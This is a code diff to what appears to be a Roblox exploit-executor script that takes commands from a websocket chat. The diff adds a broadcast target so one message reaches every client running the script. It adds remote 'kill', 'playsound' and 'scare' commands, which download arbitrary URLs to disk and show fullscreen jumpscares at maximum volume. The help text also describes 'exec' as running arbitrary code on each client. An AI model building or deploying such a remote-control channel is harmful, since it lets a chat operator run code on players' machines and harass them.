@@ -86,11 +86,14 @@ local function sendHackChat(text)
 end
 
 local function sendHelp()
-    sendHackChat([[commands:
+    sendHackChat([[commands (target with ,<nick>, or ,all / ,everyone for every client):
 - help : show this command list
-- exec <text> : print <text> to console
+- exec <code> : run Luau code on the client
 - say <text> : send chat message in game
 - kick [reason] : kick local player with optional reason
+- kill : kill local player
+- playsound <url> [volume|max] : play an mp3 from a url (replaces current sound; no url = stop)
+- scare <image url> [duration | sound url] [duration] : fullscreen image, optional sound cut off at duration
 - notify <title> [| text] [| duration] : show notification (default 5s)]])
 end
 
@@ -195,6 +198,176 @@ local function sendNotification(rawArgs)
     end)
 end
 
+
+local function playSound(rawArgs)
+    -- Stop whatever is currently playing first
+    if session.currentSound then
+        pcall(function()
+            session.currentSound:Stop()
+            session.currentSound:Destroy()
+        end)
+        session.currentSound = nil
+    end
+
+    local trimmed = (rawArgs or ""):match("^%s*(.-)%s*$")
+    if trimmed == "" then
+        return -- playsound with no url just stops the current sound
+    end
+
+    -- Figure out where the url ends: if the last word is a number or
+    -- "max", that's the volume and everything before it is the url.
+    local url = trimmed
+    local volume = 1
+    local beforeLast, lastWord = trimmed:match("^(.-)%s+(%S+)$")
+    if beforeLast and lastWord then
+        if lastWord:lower() == "max" then
+            url = beforeLast
+            volume = 10
+        elseif tonumber(lastWord) then
+            url = beforeLast
+            volume = tonumber(lastWord)
+        end
+    end
+    url = url:match("^%s*(.-)%s*$")
+
+    -- RAM cache so repeat plays don't re-download (avoids HTTP 429)
+    local env2 = (type(getgenv) == "function" and getgenv()) or _G
+    env2.__lair_sound_cache = env2.__lair_sound_cache or {}
+    local assetId = env2.__lair_sound_cache[url]
+    if not assetId then
+        local fileName = "lair_snd_" .. tostring(math.random(100000, 999999)) .. ".mp3"
+        local okDl = pcall(function()
+            writefile(fileName, game:HttpGet(url))
+        end)
+        if not okDl then
+            sendHackChat("playsound: download failed for " .. url)
+            return
+        end
+        assetId = getcustomasset(fileName)
+        env2.__lair_sound_cache[url] = assetId
+    end
+
+    local sound = Instance.new("Sound")
+    sound.SoundId = assetId
+    sound.Volume = volume
+    sound.Parent = game:GetService("SoundService")
+    session.currentSound = sound
+    sound:Play()
+end
+
+
+local function getCachedAsset(url, ext)
+    local env2 = (type(getgenv) == "function" and getgenv()) or _G
+    env2.__lair_asset_cache = env2.__lair_asset_cache or {}
+    local assetId = env2.__lair_asset_cache[url]
+    if assetId then
+        return assetId
+    end
+    local fileName = "lair_" .. tostring(math.random(100000, 999999)) .. ext
+    local okDl = pcall(function()
+        writefile(fileName, game:HttpGet(url))
+    end)
+    if not okDl then
+        return nil
+    end
+    assetId = getcustomasset(fileName)
+    env2.__lair_asset_cache[url] = assetId
+    return assetId
+end
+
+local function scare(rawArgs)
+    -- Kill any scare already on screen
+    if session.currentScare then
+        pcall(function()
+            session.currentScare:Destroy()
+        end)
+        session.currentScare = nil
+    end
+
+    local tokens = {}
+    for token in (rawArgs or ""):gmatch("%S+") do
+        table.insert(tokens, token)
+    end
+    if #tokens == 0 then
+        return
+    end
+
+    local imageUrl = tokens[1]
+    local soundUrl = nil
+    local duration = nil
+    for i = 2, #tokens do
+        local token = tokens[i]
+        if tonumber(token) then
+            duration = tonumber(token)
+        elseif token:match("^https?://") then
+            soundUrl = token
+        end
+    end
+
+    local imageAsset = getCachedAsset(imageUrl, ".png")
+    if not imageAsset then
+        sendHackChat("scare: image download failed for " .. imageUrl)
+        return
+    end
+
+    local parent = (gethui and gethui()) or game:GetService("CoreGui")
+    local gui = Instance.new("ScreenGui")
+    gui.Name = "ScareOverlay"
+    gui.IgnoreGuiInset = true
+    gui.DisplayOrder = 999
+    gui.ResetOnSpawn = false
+    gui.Parent = parent
+    session.currentScare = gui
+
+    local img = Instance.new("ImageLabel")
+    img.Size = UDim2.fromScale(1, 1)
+    img.BackgroundColor3 = Color3.new(0, 0, 0)
+    img.BackgroundTransparency = 0
+    img.BorderSizePixel = 0
+    img.Image = imageAsset
+    img.ScaleType = Enum.ScaleType.Stretch
+    img.ZIndex = 999
+    img.Parent = gui
+
+    local sound = nil
+    if soundUrl then
+        local soundAsset = getCachedAsset(soundUrl, ".mp3")
+        if soundAsset then
+            sound = Instance.new("Sound")
+            sound.SoundId = soundAsset
+            sound.Volume = 10
+            sound.Parent = gui
+            sound:Play()
+        else
+            sendHackChat("scare: sound download failed for " .. soundUrl)
+        end
+    end
+
+    if not duration then
+        if sound then
+            -- No duration given: stay up until the sound ends
+            local waited = 0
+            while sound.TimeLength == 0 and waited < 5 do
+                task.wait(0.1)
+                waited += 0.1
+            end
+            duration = sound.TimeLength > 0 and sound.TimeLength or 3
+        else
+            duration = 3
+        end
+    end
+
+    task.delay(duration, function()
+        -- Destroying the gui cuts the sound off too
+        if session.currentScare == gui then
+            session.currentScare = nil
+        end
+        pcall(function()
+            gui:Destroy()
+        end)
+    end)
+end
+
 local function handleCommand(commandBody)
     local cmd, arg = commandBody:match("^%s*(%S+)%s*(.*)$")
     if not cmd then
@@ -218,6 +391,20 @@ local function handleCommand(commandBody)
                 localPlayer:Kick()
             end
         end)
+    elseif lowerCmd == "kill" then
+        pcall(function()
+            local character = localPlayer.Character
+            local humanoid = character and character:FindFirstChildOfClass("Humanoid")
+            if humanoid then
+                humanoid.Health = 0
+            elseif character then
+                character:BreakJoints()
+            end
+        end)
+    elseif lowerCmd == "playsound" then
+        playSound(arg)
+    elseif lowerCmd == "scare" then
+        scare(arg)
     elseif lowerCmd == "notify" then
         sendNotification(arg)
     else
@@ -287,9 +474,15 @@ trackConnection(ws.OnMessage, function(rawMessage)
     elseif cmd == "chat" and type(payload.text) == "string" then
         local prefix, messageBody = payload.text:match("^%s*,([^%s]+)%s+(.+)$")
         if prefix and messageBody then
-            local targetNick = resolveClosestMember(prefix)
-            if targetNick == username then
+            local lowerPrefix = prefix:lower()
+            if lowerPrefix == "all" or lowerPrefix == "everyone" then
+                -- Broadcast: every client running lair runs this
                 handleCommand(messageBody)
+            else
+                local targetNick = resolveClosestMember(prefix)
+                if targetNick == username then
+                    handleCommand(messageBody)
+                end
             end
         end
     end
